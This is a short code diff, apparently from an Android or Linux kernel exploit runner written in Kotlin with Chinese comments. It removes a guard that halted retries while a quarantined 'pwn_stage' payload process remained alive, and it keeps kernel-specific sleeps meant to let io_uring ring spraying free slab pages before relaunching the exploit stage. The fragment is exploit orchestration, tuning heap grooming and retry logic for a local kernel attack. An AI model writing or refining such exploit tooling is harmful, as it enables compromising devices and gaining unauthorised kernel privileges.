@@ -1218,20 +1218,6 @@ done
                         // 否则 STAGEA_INVALID 失败时日志里只有一行结果，看不到 recv/errno/slide 细节。
                         dumpDiagnostics(terminal)
                         killPwn()
-                        // QUARANTINE 后 payload 为保住危险 fd 会忽略 SIGTERM 并 pause()，
-                        // pkill 杀不掉；若再启动第二个 pwn_stage 会叠出 2500+ io_uring 环
-                        // 与悬挂描述符双份占用，是 11:03 异常中断的诱因。
-                        // AGI-AN00 检测到隔离进程仍在则直接收口，要求完整重启清内核态。
-                        if (agi240Kernel &&
-                            execSafe("pgrep -x pwn_stage | head -1").trim().isNotEmpty()
-                        ) {
-                            onProgress("Stage A 已命中但二次采样失效，危险描述符已隔离；请完整重启后重试")
-                            dumpDiagnostics(terminal)
-                            if (fatalOnMiss) throw IllegalStateException(
-                                "Stage A 已命中但二次采样失效（危险描述符已隔离），请完整重启后重试"
-                            )
-                            return false
-                        }
                         // 多等一点让上一轮 2500+ io_uring 环释放的 slab 页真正归还 buddy
                         Thread.sleep(if (lgeKernel || alt839Kernel) 1500 else 500)
                         startStage(
